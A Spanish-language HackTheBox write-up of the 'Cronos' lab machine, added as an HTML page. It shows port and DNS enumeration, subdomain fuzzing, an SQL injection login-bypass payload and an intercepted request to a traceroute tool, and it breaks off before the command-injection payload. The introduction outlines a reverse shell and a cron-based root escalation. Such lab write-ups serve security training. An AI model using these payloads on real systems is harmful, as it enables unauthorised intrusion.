@@ -1,0 +1,593 @@
+<!DOCTYPE html>
+<html lang="es">
+
+<head>
+  <title>
+  Cronos Machine - HackTheBox · Celero0
+</title>
+  <meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<meta name="color-scheme" content="light dark">
+
+
+
+
+<meta name="author" content="Celero0">
+<meta name="description" content="Writeup de Cronos (HTB, Medium): resolución DNS inversa y fuzzing de subdominios, bypass de login con SQLi, Command Injection sobre una herramienta web y escalada abusando de un artisan de Laravel ejecutado por cron como root.">
+<meta name="keywords" content="ciberseguridad, pentesting, hacking ético, HackTheBox, writeups, redes, eJPT, CWES">
+
+
+
+	<meta name="twitter:card" content="summary">
+	<meta name="twitter:title" content="Cronos Machine - HackTheBox">
+	<meta name="twitter:description" content="Writeup de Cronos (HTB, Medium): resolución DNS inversa y fuzzing de subdominios, bypass de login con SQLi, Command Injection sobre una herramienta web y escalada abusando de un artisan de Laravel ejecutado por cron como root.">
+
+<meta property="og:url" content="https://celero0.github.io/posts/cronos/">
+	<meta property="og:site_name" content="Celero0">
+	<meta property="og:title" content="Cronos Machine - HackTheBox">
+	<meta property="og:description" content="Writeup de Cronos (HTB, Medium): resolución DNS inversa y fuzzing de subdominios, bypass de login con SQLi, Command Injection sobre una herramienta web y escalada abusando de un artisan de Laravel ejecutado por cron como root.">
+	<meta property="og:locale" content="es">
+	<meta property="og:type" content="article">
+		<meta property="article:section" content="posts">
+		<meta property="article:published_time" content="2026-12-11T02:45:00+00:00">
+		<meta property="article:modified_time" content="2026-12-11T02:45:00+00:00">
+		<meta property="article:tag" content="SQLI">
+		<meta property="article:tag" content="CommandInjection">
+		<meta property="article:tag" content="Laravel">
+		<meta property="article:tag" content="PHP">
+		<meta property="article:tag" content="DNS">
+
+
+
+
+<link rel="canonical" href="https://celero0.github.io/posts/cronos/">
+
+
+<link rel="preload" href="/fonts/fa-brands-400.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="preload" href="/fonts/fa-solid-900.woff2" as="font" type="font/woff2" crossorigin>
+
+
+  
+  
+  <link rel="stylesheet" href="/css/coder.min.10964a75b023be9166e685da0b7eb27d2f6e405448ad4674512a801b9873de6d.css" integrity="sha256-EJZKdbAjvpFm5oXaC36yfS9uQFRIrUZ0USqAG5hz3m0=" crossorigin="anonymous" media="screen" />
+
+
+
+
+
+
+  
+    
+    
+    <link rel="stylesheet" href="/css/coder-dark.min.7bae3723f236dac3024e7729da8f0d026ba33c06ce79d59f1f7a1811c81cd52c.css" integrity="sha256-e643I/I22sMCTncp2o8NAmujPAbOedWfH3oYEcgc1Sw=" crossorigin="anonymous" media="screen" />
+  
+
+
+
+ 
+
+
+  
+  
+    
+    <link rel="stylesheet" href="/scss/custom.min.610ec726cc2e9adabeec9b8f7367bd9f73d81ad586b027174f1e71af6c3a5322.css" integrity="sha256-YQ7HJswumtq&#43;7JuPc2e9n3PYGtWGsCcXTx5xr2w6UyI=" crossorigin="anonymous" media="screen" />
+  
+
+
+
+<link rel="icon" type="image/svg+xml" href="/img/favicon.svg" sizes="any">
+<link rel="icon" type="image/png" href="/img/favicon-32x32.png" sizes="32x32">
+<link rel="icon" type="image/png" href="/img/favicon-16x16.png" sizes="16x16">
+
+<link rel="apple-touch-icon" href="/images/apple-touch-icon.png">
+<link rel="apple-touch-icon" sizes="180x180" href="/images/apple-touch-icon.png">
+
+<link rel="manifest" href="/site.webmanifest">
+<link rel="mask-icon" href="/images/safari-pinned-tab.svg" color="#5bbad5">
+
+
+
+
+
+
+
+<link rel="preload" href="/fonts/site/atkinson-next.woff2" as="font" type="font/woff2" crossorigin>
+
+<script type="application/ld+json">{"@context":"https://schema.org","@type":"BlogPosting","author":{"@type":"Person","name":"Celero0","url":"https://celero0.github.io/"},"dateModified":"2026-12-11T02:45:00Z","datePublished":"2026-12-11T02:45:00Z","description":"Writeup de Cronos (HTB, Medium): resolución DNS inversa y fuzzing de subdominios, bypass de login con SQLi, Command Injection sobre una herramienta web y escalada abusando de un artisan de Laravel ejecutado por cron como root.","headline":"Cronos Machine - HackTheBox","inLanguage":"es","keywords":"SQLi, CommandInjection, Laravel, PHP, DNS","mainEntityOfPage":"https://celero0.github.io/posts/cronos/"}</script>
+
+</head>
+
+
+
+
+
+
+<body class="preload-transitions colorscheme-dark">
+  <a class="skip-link" href="#contenido">Saltar al contenido</a>
+
+  <main class="wrapper">
+    <nav class="navigation">
+  <section class="container">
+    
+    <a class="navigation-title" href="https://celero0.github.io/">
+      Celero0
+    </a>
+    
+    
+      <input type="checkbox" id="menu-toggle" />
+      <label class="menu-button float-right" for="menu-toggle">
+        <i class="fa-solid fa-bars fa-fw" aria-hidden="true"></i>
+      </label>
+      <ul class="navigation-list">
+        
+          
+            
+            
+            <li class="navigation-item">
+              <a class="navigation-link  is-active" href="/posts/" aria-current="true">Writeups</a>
+            </li>
+          
+            
+            
+            <li class="navigation-item">
+              <a class="navigation-link " href="/labs/">Labs</a>
+            </li>
+          
+            
+            
+            <li class="navigation-item">
+              <a class="navigation-link " href="/projects/">Proyectos</a>
+            </li>
+          
+            
+            
+            <li class="navigation-item">
+              <a class="navigation-link " href="/about/">About</a>
+            </li>
+          
+        
+        
+        
+          <li class="navigation-item nav-toggle-item">
+            <button id="dark-mode-toggle" class="colorscheme-toggle nav-toggle" type="button" aria-label="Cambiar entre modo claro y oscuro">
+              <i class="fa-solid fa-adjust fa-fw" aria-hidden="true"></i>
+            </button>
+          </li>
+        
+      </ul>
+    
+  </section>
+</nav>
+<span id="contenido" tabindex="-1"></span>
+
+
+    <div class="content">
+      
+  <section class="container post has-toc">
+   <div class="post-layout">
+    <article>
+      <header>
+        <div class="post-title">
+          <h1 class="title">
+            <a class="title-link" href="https://celero0.github.io/posts/cronos/">Cronos</a>
+          </h1>
+        </div>
+        <div class="post-meta">
+          <div class="date">
+            <span class="posted-on">
+              <i class="fa-solid fa-calendar" aria-hidden="true"></i>
+              <time datetime="2026-12-11T02:45:00Z">
+                11 de diciembre de 2026
+              </time>
+            </span>
+            <span class="reading-time">
+              <i class="fa-solid fa-clock" aria-hidden="true"></i>
+              8 minutos de lectura.
+            </span>
+          </div>
+          
+          
+          <dl class="target-sheet">
+            <div><dt>Sistema</dt><dd>Linux</dd></div>
+            <div><dt>Dificultad</dt><dd><span class="diff diff-medium">Medium</span></dd></div>
+            <div><dt>Tipo</dt><dd>Máquina</dd></div>
+          </dl>
+          
+          
+          
+          
+          <ul class="post-tags" aria-label="Tags">
+            <li><a href="/tags/sqli/">SQLI</a></li><li><a href="/tags/commandinjection/">CommandInjection</a></li><li><a href="/tags/laravel/">Laravel</a></li><li><a href="/tags/php/">PHP</a></li><li><a href="/tags/dns/">DNS</a></li>
+          </ul>
+          
+        </div>
+      </header>
+
+      <div class="post-content">
+        
+        
+  <details class="toc toc-inline">
+    <summary>Contenido</summary>
+    <nav >
+  <ul>
+    <li><a href="#introducción">Introducción</a></li>
+    <li><a href="#enumeración-nmap">Enumeración Nmap</a></li>
+    <li><a href="#enumeración-dns">Enumeración DNS</a></li>
+    <li><a href="#enumeración-http">Enumeración HTTP</a></li>
+    <li><a href="#bypass-de-login-mediante-sqli">Bypass de Login mediante SQLi</a></li>
+    <li><a href="#command-injection">Command Injection</a></li>
+    <li><a href="#escalada-de-privilegios">Escalada de privilegios</a></li>
+    <li><a href="#conclusión">Conclusión</a></li>
+  </ul>
+</nav>
+  </details>
+        <h1 id="introducción">
+  Introducción
+  <a class="heading-link" href="#introducci%c3%b3n">
+    <i class="fa-solid fa-link" aria-hidden="true" title="Link to heading"></i>
+    <span class="sr-only">Link to heading</span>
+  </a>
+</h1>
+<p><strong>Cronos</strong> es una máquina Linux de HackTheBox de dificultad <strong>Medium</strong>. El punto de entrada parte de un servicio <code>DNS</code> expuesto, que mediante una resolución inversa permite descubrir el dominio <code>cronos.htb</code> y, a partir de él, enumerar mediante fuzzing los subdominios <code>admin</code> y <code>www</code>. El subdominio <code>admin.cronos.htb</code> aloja un panel de login vulnerable a inyección SQL (<code>SQLi</code>), lo que permite saltarse la autenticación. Ya dentro, una herramienta web (<em>Net Tool v0.1</em>) que ejecuta <code>traceroute</code> resulta vulnerable a <strong>Command Injection</strong>, con la que se obtiene una reverse shell como <code>www-data</code>. Para la escalada de privilegios se identifica, mediante <code>pspy</code>, una tarea <code>cron</code> que ejecuta el <code>artisan</code> de Laravel (<code>/var/www/laravel/artisan</code>) como <code>root</code>; dado que ese archivo es propiedad de <code>www-data</code>, se modifica para asignar el bit <code>SUID</code> a <code>/bin/bash</code> y así obtener una shell con privilegios de <code>root</code>.</p>
+<h1 id="enumeración-nmap">
+  Enumeración Nmap
+  <a class="heading-link" href="#enumeraci%c3%b3n-nmap">
+    <i class="fa-solid fa-link" aria-hidden="true" title="Link to heading"></i>
+    <span class="sr-only">Link to heading</span>
+  </a>
+</h1>
+<p>Se realiza un escaneo de puertos abiertos:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo nmap -p- --open -sS --max-rate <span style="color:#a5d6ff">2000</span> -n -Pn 10.129.227.211 -oG allPorts
+</span></span></code></pre></div><p>El resultado del escaneo revela 3 puertos abiertos, correspondientes al 22, 53 y 80. A continuación se realiza un escaneo de versiones y servicios sobre los puertos:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nmap -p22,53,80 -sCV 10.129.227.211 -oN portServices
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>Starting Nmap 7.99 <span style="color:#ff7b72;font-weight:bold">(</span> https://nmap.org <span style="color:#ff7b72;font-weight:bold">)</span> at 2026-12-10 20:57 -0500
+</span></span><span style="display:flex;"><span>Nmap scan report <span style="color:#ff7b72">for</span> 10.129.227.211
+</span></span><span style="display:flex;"><span>Host is up <span style="color:#ff7b72;font-weight:bold">(</span>0.15s latency<span style="color:#ff7b72;font-weight:bold">)</span>.
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>PORT   STATE SERVICE VERSION
+</span></span><span style="display:flex;"><span>22/tcp open  ssh     OpenSSH 7.2p2 Ubuntu 4ubuntu2.1 <span style="color:#ff7b72;font-weight:bold">(</span>Ubuntu Linux; protocol 2.0<span style="color:#ff7b72;font-weight:bold">)</span>
+</span></span><span style="display:flex;"><span>| ssh-hostkey: 
+</span></span><span style="display:flex;"><span>|   <span style="color:#a5d6ff">2048</span> 18:b9:73:82:6f:26:c7:78:8f:1b:39:88:d8:02:ce:e8 <span style="color:#ff7b72;font-weight:bold">(</span>RSA<span style="color:#ff7b72;font-weight:bold">)</span>
+</span></span><span style="display:flex;"><span>|   <span style="color:#a5d6ff">256</span> 1a:e6:06:a6:05:0b:bb:41:92:b0:28:bf:7f:e5:96:3b <span style="color:#ff7b72;font-weight:bold">(</span>ECDSA<span style="color:#ff7b72;font-weight:bold">)</span>
+</span></span><span style="display:flex;"><span>|_  <span style="color:#a5d6ff">256</span> 1a:0e:e7:ba:00:cc:02:01:04:cd:a3:a9:3f:5e:22:20 <span style="color:#ff7b72;font-weight:bold">(</span>ED25519<span style="color:#ff7b72;font-weight:bold">)</span>
+</span></span><span style="display:flex;"><span>53/tcp open  domain  ISC BIND 9.10.3-P4 <span style="color:#ff7b72;font-weight:bold">(</span>Ubuntu Linux<span style="color:#ff7b72;font-weight:bold">)</span>
+</span></span><span style="display:flex;"><span>| dns-nsid: 
+</span></span><span style="display:flex;"><span>|_  bind.version: 9.10.3-P4-Ubuntu
+</span></span><span style="display:flex;"><span>80/tcp open  http    Apache httpd 2.4.18 <span style="color:#ff7b72;font-weight:bold">((</span>Ubuntu<span style="color:#ff7b72;font-weight:bold">))</span>
+</span></span><span style="display:flex;"><span>|_http-title: Apache2 Ubuntu Default Page: It works
+</span></span><span style="display:flex;"><span>|_http-server-header: Apache/2.4.18 <span style="color:#ff7b72;font-weight:bold">(</span>Ubuntu<span style="color:#ff7b72;font-weight:bold">)</span>
+</span></span><span style="display:flex;"><span>Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+</span></span><span style="display:flex;"><span>Nmap <span style="color:#ff7b72">done</span>: <span style="color:#a5d6ff">1</span> IP address <span style="color:#ff7b72;font-weight:bold">(</span><span style="color:#a5d6ff">1</span> host up<span style="color:#ff7b72;font-weight:bold">)</span> scanned in 16.71 seconds
+</span></span></code></pre></div><p>Del resultado vemos que está corriendo un servicio <code>DNS</code>, por lo cual podemos consultarlo para descubrir nombres de dominio y ampliar la superficie de ataque.</p>
+<h1 id="enumeración-dns">
+  Enumeración DNS
+  <a class="heading-link" href="#enumeraci%c3%b3n-dns">
+    <i class="fa-solid fa-link" aria-hidden="true" title="Link to heading"></i>
+    <span class="sr-only">Link to heading</span>
+  </a>
+</h1>
+<p>Como no tenemos aún ningún nombre de dominio, podemos utilizar la herramienta <code>dig</code> para realizar una resolución inversa (consulta <code>PTR</code>):</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>dig -x 10.129.227.211 @10.129.227.211
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>; &lt;&lt;&gt;&gt; DiG 9.20.26-1-Debian &lt;&lt;&gt;&gt; -x 10.129.227.211 @10.129.227.211
+</span></span><span style="display:flex;"><span>;; global options: +cmd
+</span></span><span style="display:flex;"><span>;; Got answer:
+</span></span><span style="display:flex;"><span>;; -&gt;&gt;HEADER<span style="color:#a5d6ff">&lt;&lt;- opco</span>de: QUERY, status: NOERROR, id: <span style="color:#a5d6ff">33747</span>
+</span></span><span style="display:flex;"><span>;; flags: qr aa rd ra; QUERY: 1, ANSWER: 1, AUTHORITY: 1, ADDITIONAL: <span style="color:#a5d6ff">2</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>;; OPT PSEUDOSECTION:
+</span></span><span style="display:flex;"><span>; EDNS: version: 0, flags:; udp: <span style="color:#a5d6ff">4096</span>
+</span></span><span style="display:flex;"><span>;; QUESTION SECTION:
+</span></span><span style="display:flex;"><span>;211.227.129.10.in-addr.arpa.   IN      PTR
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>;; ANSWER SECTION:
+</span></span><span style="display:flex;"><span>211.227.129.10.in-addr.arpa. <span style="color:#a5d6ff">604800</span> IN  PTR     ns1.cronos.htb.
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>;; AUTHORITY SECTION:
+</span></span><span style="display:flex;"><span>129.10.in-addr.arpa.    <span style="color:#a5d6ff">604800</span>  IN      NS      ns1.cronos.htb.
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>;; ADDITIONAL SECTION:
+</span></span><span style="display:flex;"><span>ns1.cronos.htb.         <span style="color:#a5d6ff">604800</span>  IN      A       10.10.10.13
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>;; Query time: <span style="color:#a5d6ff">159</span> msec
+</span></span><span style="display:flex;"><span>;; SERVER: 10.129.227.211#53<span style="color:#ff7b72;font-weight:bold">(</span>10.129.227.211<span style="color:#ff7b72;font-weight:bold">)</span> <span style="color:#ff7b72;font-weight:bold">(</span>UDP<span style="color:#ff7b72;font-weight:bold">)</span>
+</span></span><span style="display:flex;"><span>;; WHEN: Thu Dec <span style="color:#a5d6ff">10</span> 21:00:02 EST <span style="color:#a5d6ff">2026</span>
+</span></span><span style="display:flex;"><span>;; MSG SIZE  rcvd: <span style="color:#a5d6ff">114</span>
+</span></span></code></pre></div><p>Encontramos el nombre de dominio <code>cronos.htb</code>, además del subdominio <code>ns1.cronos.htb</code>, por lo cual los agregamos a nuestro <code>/etc/hosts</code>:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cat /etc/hosts | tail -n <span style="color:#a5d6ff">1</span>
+</span></span><span style="display:flex;"><span>10.129.227.211  cronos.htb ns1.cronos.htb
+</span></span></code></pre></div><p>Con el nombre de dominio, ahora podemos realizar un fuzzing para encontrar otros subdominios, con el siguiente comando:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ffuf -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt -u http://cronos.htb/ -H <span style="color:#a5d6ff">&#34;Host: FUZZ.cronos.htb&#34;</span> -fs <span style="color:#a5d6ff">11439</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>________________________________________________
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span> :: Method           : GET
+</span></span><span style="display:flex;"><span> :: URL              : http://cronos.htb/
+</span></span><span style="display:flex;"><span> :: Wordlist         : FUZZ: /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt
+</span></span><span style="display:flex;"><span> :: Header           : Host: FUZZ.cronos.htb
+</span></span><span style="display:flex;"><span> :: Follow redirects : false
+</span></span><span style="display:flex;"><span> :: Calibration      : false
+</span></span><span style="display:flex;"><span> :: Timeout          : <span style="color:#a5d6ff">10</span>
+</span></span><span style="display:flex;"><span> :: Threads          : <span style="color:#a5d6ff">40</span>
+</span></span><span style="display:flex;"><span> :: Matcher          : Response status: 200-299,301,302,307,401,403,405,500
+</span></span><span style="display:flex;"><span> :: Filter           : Response size: <span style="color:#a5d6ff">11439</span>
+</span></span><span style="display:flex;"><span>________________________________________________
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>admin                   <span style="color:#ff7b72;font-weight:bold">[</span>Status: 200, Size: 1547, Words: 525, Lines: 57, Duration: 159ms<span style="color:#ff7b72;font-weight:bold">]</span>
+</span></span><span style="display:flex;"><span>www                     <span style="color:#ff7b72;font-weight:bold">[</span>Status: 200, Size: 2319, Words: 990, Lines: 86, Duration: 2717ms<span style="color:#ff7b72;font-weight:bold">]</span>
+</span></span><span style="display:flex;"><span>:: Progress: <span style="color:#ff7b72;font-weight:bold">[</span>4989/4989<span style="color:#ff7b72;font-weight:bold">]</span> :: Job <span style="color:#ff7b72;font-weight:bold">[</span>1/1<span style="color:#ff7b72;font-weight:bold">]</span> :: <span style="color:#a5d6ff">258</span> req/sec :: Duration: <span style="color:#ff7b72;font-weight:bold">[</span>0:00:23<span style="color:#ff7b72;font-weight:bold">]</span> :: Errors: <span style="color:#a5d6ff">0</span> ::
+</span></span></code></pre></div><p>Donde encontramos los subdominios <code>admin</code> y <code>www</code>, por lo cual los agregamos nuevamente al <code>/etc/hosts</code>:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cat /etc/hosts | tail -n <span style="color:#a5d6ff">1</span>
+</span></span><span style="display:flex;"><span>10.129.227.211  cronos.htb ns1.cronos.htb admin.cronos.htb www.cronos.htb
+</span></span></code></pre></div><h1 id="enumeración-http">
+  Enumeración HTTP
+  <a class="heading-link" href="#enumeraci%c3%b3n-http">
+    <i class="fa-solid fa-link" aria-hidden="true" title="Link to heading"></i>
+    <span class="sr-only">Link to heading</span>
+  </a>
+</h1>
+<p>Para profundizar el análisis utilizaremos <code>whatweb</code>, de la siguiente forma:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>whatweb http://ns1.cronos.htb
+</span></span><span style="display:flex;"><span>http://ns1.cronos.htb <span style="color:#ff7b72;font-weight:bold">[</span><span style="color:#a5d6ff">200</span> OK<span style="color:#ff7b72;font-weight:bold">]</span> Apache<span style="color:#ff7b72;font-weight:bold">[</span>2.4.18<span style="color:#ff7b72;font-weight:bold">]</span>, Country<span style="color:#ff7b72;font-weight:bold">[</span>RESERVED<span style="color:#ff7b72;font-weight:bold">][</span>ZZ<span style="color:#ff7b72;font-weight:bold">]</span>, HTTPServer<span style="color:#ff7b72;font-weight:bold">[</span>Ubuntu Linux<span style="color:#ff7b72;font-weight:bold">][</span>Apache/2.4.18 <span style="color:#ff7b72;font-weight:bold">(</span>Ubuntu<span style="color:#ff7b72;font-weight:bold">)]</span>, IP<span style="color:#ff7b72;font-weight:bold">[</span>10.129.227.211<span style="color:#ff7b72;font-weight:bold">]</span>, Title<span style="color:#ff7b72;font-weight:bold">[</span>Apache2 Ubuntu Default Page: It works<span style="color:#ff7b72;font-weight:bold">]</span>
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>whatweb http://admin.cronos.htb
+</span></span><span style="display:flex;"><span>http://admin.cronos.htb <span style="color:#ff7b72;font-weight:bold">[</span><span style="color:#a5d6ff">200</span> OK<span style="color:#ff7b72;font-weight:bold">]</span> Apache<span style="color:#ff7b72;font-weight:bold">[</span>2.4.18<span style="color:#ff7b72;font-weight:bold">]</span>, Cookies<span style="color:#ff7b72;font-weight:bold">[</span>PHPSESSID<span style="color:#ff7b72;font-weight:bold">]</span>, Country<span style="color:#ff7b72;font-weight:bold">[</span>RESERVED<span style="color:#ff7b72;font-weight:bold">][</span>ZZ<span style="color:#ff7b72;font-weight:bold">]</span>, HTTPServer<span style="color:#ff7b72;font-weight:bold">[</span>Ubuntu Linux<span style="color:#ff7b72;font-weight:bold">][</span>Apache/2.4.18 <span style="color:#ff7b72;font-weight:bold">(</span>Ubuntu<span style="color:#ff7b72;font-weight:bold">)]</span>, IP<span style="color:#ff7b72;font-weight:bold">[</span>10.129.227.211<span style="color:#ff7b72;font-weight:bold">]</span>, Title<span style="color:#ff7b72;font-weight:bold">[</span>Login Page<span style="color:#ff7b72;font-weight:bold">]</span>
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>whatweb http://www.cronos.htb
+</span></span><span style="display:flex;"><span>http://www.cronos.htb <span style="color:#ff7b72;font-weight:bold">[</span><span style="color:#a5d6ff">200</span> OK<span style="color:#ff7b72;font-weight:bold">]</span> Apache<span style="color:#ff7b72;font-weight:bold">[</span>2.4.18<span style="color:#ff7b72;font-weight:bold">]</span>, Cookies<span style="color:#ff7b72;font-weight:bold">[</span>XSRF-TOKEN,laravel_session<span style="color:#ff7b72;font-weight:bold">]</span>, Country<span style="color:#ff7b72;font-weight:bold">[</span>RESERVED<span style="color:#ff7b72;font-weight:bold">][</span>ZZ<span style="color:#ff7b72;font-weight:bold">]</span>, HTML5, HTTPServer<span style="color:#ff7b72;font-weight:bold">[</span>Ubuntu Linux<span style="color:#ff7b72;font-weight:bold">][</span>Apache/2.4.18 <span style="color:#ff7b72;font-weight:bold">(</span>Ubuntu<span style="color:#ff7b72;font-weight:bold">)]</span>, HttpOnly<span style="color:#ff7b72;font-weight:bold">[</span>laravel_session<span style="color:#ff7b72;font-weight:bold">]</span>, IP<span style="color:#ff7b72;font-weight:bold">[</span>10.129.227.211<span style="color:#ff7b72;font-weight:bold">]</span>, Laravel, Title<span style="color:#ff7b72;font-weight:bold">[</span>Cronos<span style="color:#ff7b72;font-weight:bold">]</span>, X-UA-Compatible<span style="color:#ff7b72;font-weight:bold">[</span><span style="color:#79c0ff">IE</span><span style="color:#ff7b72;font-weight:bold">=</span>edge<span style="color:#ff7b72;font-weight:bold">]</span>
+</span></span></code></pre></div><p>En el resultado identificamos que la web usa <code>Laravel</code>, por lo cual podemos suponer que el lenguaje que corre por detrás es <code>PHP</code>; además vemos la cookie <code>PHPSESSID</code>, lo cual reafirma la suposición.</p>
+<h1 id="bypass-de-login-mediante-sqli">
+  Bypass de Login mediante SQLi
+  <a class="heading-link" href="#bypass-de-login-mediante-sqli">
+    <i class="fa-solid fa-link" aria-hidden="true" title="Link to heading"></i>
+    <span class="sr-only">Link to heading</span>
+  </a>
+</h1>
+<p>Si vamos al subdominio <code>admin.cronos.htb</code> nos encontramos con una página de <code>login</code>.</p>
+<img alt="Captura de Cronos Machine: Bypass de Login mediante SQLi" width="1246" height="627" decoding="async" src="/images/Pasted image 20261210231557.png">
+<p>Como no contamos con credenciales válidas, probamos algunas credenciales comunes, pero sin éxito, por lo cual intentamos realizar un bypass mediante <code>SQLi</code> con el siguiente payload:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span><span style="color:#79c0ff">username</span><span style="color:#ff7b72;font-weight:bold">=</span>admin<span style="color:#a5d6ff">&#39; -- -&amp;password=admin&#39;</span> -- -
+</span></span></code></pre></div><img alt="Captura de Cronos Machine: Bypass de Login mediante SQLi" width="1212" height="533" loading="lazy" decoding="async" src="/images/Pasted image 20261210232025.png">
+<p>Tras ello se nos redirige a <code>/welcome.php</code>, donde encontramos una herramienta llamada <code>Net Tool v0.1</code>.</p>
+<img alt="Captura de Cronos Machine: Bypass de Login mediante SQLi" width="708" height="326" loading="lazy" decoding="async" src="/images/Pasted image 20261210232409.png">
+<h1 id="command-injection">
+  Command Injection
+  <a class="heading-link" href="#command-injection">
+    <i class="fa-solid fa-link" aria-hidden="true" title="Link to heading"></i>
+    <span class="sr-only">Link to heading</span>
+  </a>
+</h1>
+<p>Vemos que la herramienta ejecuta <code>traceroute</code> sobre una IP de destino que nosotros indicamos. Si interceptamos la petición con <code>Burp Suite</code>, tenemos lo siguiente:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-http" data-lang="http"><span style="display:flex;"><span><span style="color:#d2a8ff;font-weight:bold">POST</span> <span style="color:#ff7b72">/welcome.php</span> <span style="color:#ff7b72">HTTP</span><span style="color:#ff7b72;font-weight:bold">/</span><span style="color:#a5d6ff">1.1</span>
+</span></span><span style="display:flex;"><span>Host<span style="color:#ff7b72;font-weight:bold">:</span> <span style="color:#a5d6ff">admin.cronos.htb</span>
+</span></span><span style="display:flex;"><span>User-Agent<span style="color:#ff7b72;font-weight:bold">:</span> <span style="color:#a5d6ff">Mozilla/5.0 (X11; Linux x86_64; rv:140.0) Gecko/20100101 Firefox/140.0</span>
+</span></span><span style="display:flex;"><span>Accept<span style="color:#ff7b72;font-weight:bold">:</span> <span style="color:#a5d6ff">text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8</span>
+</span></span><span style="display:flex;"><span>Accept-Language<span style="color:#ff7b72;font-weight:bold">:</span> <span style="color:#a5d6ff">en-US,en;q=0.5</span>
+</span></span><span style="display:flex;"><span>Accept-Encoding<span style="color:#ff7b72;font-weight:bold">:</span> <span style="color:#a5d6ff">gzip, deflate, br</span>
+</span></span><span style="display:flex;"><span>Content-Type<span style="color:#ff7b72;font-weight:bold">:</span> <span style="color:#a5d6ff">application/x-www-form-urlencoded</span>
+</span></span><span style="display:flex;"><span>Content-Length<span style="color:#ff7b72;font-weight:bold">:</span> <span style="color:#a5d6ff">31</span>
+</span></span><span style="display:flex;"><span>Origin<span style="color:#ff7b72;font-weight:bold">:</span> <span style="color:#a5d6ff">http://admin.cronos.htb</span>
+</span></span><span style="display:flex;"><span>Connection<span style="color:#ff7b72;font-weight:bold">:</span> <span style="color:#a5d6ff">keep-alive</span>
+</span></span><span style="display:flex;"><span>Referer<span style="color:#ff7b72;font-weight:bold">:</span> <span style="color:#a5d6ff">http://admin.cronos.htb/welcome.php</span>
+</span></span><span style="display:flex;"><span>Cookie<span style="color:#ff7b72;font-weight:bold">:</span> <span style="color:#a5d6ff">PHPSESSID=ck5jf8jf5e7tf2uqdovsabv0s4</span>
+</span></span><span style="display:flex;"><span>Upgrade-Insecure-Requests<span style="color:#ff7b72;font-weight:bold">:</span> <span style="color:#a5d6ff">1</span>
+</span></span><span style="display:flex;"><span>Priority<span style="color:#ff7b72;font-weight:bold">:</span> <span style="color:#a5d6ff">u=0, i</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>command=traceroute&amp;host=8.8.8.8
+</span></span></code></pre></div><p>Podemos intentar realizar un <code>command injection</code>; para ello insertamos el siguiente payload:</p>
